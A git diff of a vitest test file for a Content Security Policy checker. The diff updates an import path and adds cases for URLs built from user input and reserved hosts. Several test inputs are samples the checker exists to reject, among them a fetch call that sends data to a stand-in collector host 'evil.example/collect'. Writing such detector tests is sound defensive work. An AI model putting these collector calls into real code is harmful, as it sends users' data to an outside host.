@@ -3,7 +3,7 @@ import { mkdtempSync, mkdirSync, rmSync, writeFileSync } from 'node:fs';
 import { tmpdir } from 'node:os';
 import { join } from 'node:path';
 import { afterEach, describe, expect, it } from 'vitest';
-import { checkCss, checkDist, checkHtml, checkJs } from '../scripts/check-csp.mjs';
+import { checkCss, checkDist, checkHtml, checkJs } from '../../web-shared/scripts/check-csp.mjs';
 
 const dirs = [];
 afterEach(() => {
@@ -47,7 +47,13 @@ describe('check-csp', () => {
     expect(checkJs('a.js', 'const f = new Function("return 1")')).toHaveLength(1);
     expect(checkJs('a.js', 'el.setAttribute("style","x")')).toHaveLength(1);
     expect(checkJs('a.js', 'fetch("https://evil.example/collect")')).toHaveLength(1);
-    expect(checkJs('a.js', 'const retrieval = x.eval; obj.evaluate(1)')).toEqual([]); // not eval(
+    expect(checkJs('a.js', 'const retrieval = x.eval; obj.evaluate(1)')).toEqual([]);
+  });
+
+  it('accepts links made from what a person typed and hosts that never exist', () => {
+    expect(checkJs('a.js', 'const link = `https://${text}`')).toEqual([]);
+    expect(checkJs('a.js', 'new URL(address, "https://mail.invalid")')).toEqual([]);
+    expect(checkJs('a.js', 'fetch("https://mail.invalid.example/collect")')).toHaveLength(1);
   });
 
   it('rejects data URLs and external imports in CSS', () => {
